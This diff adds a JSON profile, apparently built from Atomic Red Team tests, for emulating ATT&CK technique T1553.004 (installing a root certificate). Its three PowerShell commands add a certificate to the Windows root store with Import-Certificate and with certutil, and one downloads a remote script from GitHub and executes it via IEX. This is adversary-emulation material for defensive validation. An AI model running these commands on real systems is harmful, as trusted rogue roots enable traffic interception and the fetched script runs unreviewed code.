@@ -1,0 +1,41 @@
+{
+  "profile_id": "profile_t1553_004",
+  "name": "T1553.004: Subvert Trust Controls: Install Root Certificate",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1553.004.",
+  "technique_ids": [
+    "T1553.004"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1553.004",
+      "technique_name": "Subvert Trust Controls: Install Root Certificate",
+      "name": "Install root CA on Windows",
+      "auto_generated_guid": "76f49d86-5eb1-461a-a032-a480f86652f1",
+      "executor": "powershell",
+      "command": "$cert = Import-Certificate -FilePath #{pfx_path} -CertStoreLocation Cert:\\LocalMachine\\My\nMove-Item -Path $cert.PSPath -Destination \"Cert:\\LocalMachine\\Root\"\n"
+    },
+    {
+      "technique_id": "T1553.004",
+      "technique_name": "Subvert Trust Controls: Install Root Certificate",
+      "name": "Install root CA on Windows with certutil",
+      "auto_generated_guid": "5fdb1a7a-a93c-4fbe-aa29-ddd9ef94ed1f",
+      "executor": "powershell",
+      "command": "certutil.exe -f -addstore root \"#{root_cert_path}\"\n"
+    },
+    {
+      "technique_id": "T1553.004",
+      "technique_name": "Subvert Trust Controls: Install Root Certificate",
+      "name": "Add Root Certificate to CurrentUser Certificate Store",
+      "auto_generated_guid": "ca20a3f1-42b5-4e21-ad3f-1049199ec2e0",
+      "executor": "powershell",
+      "command": "IEX (IWR 'https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1553.004/src/RemoteCertTrust.ps1' -UseBasicParsing) \n"
+    }
+  ]
+}
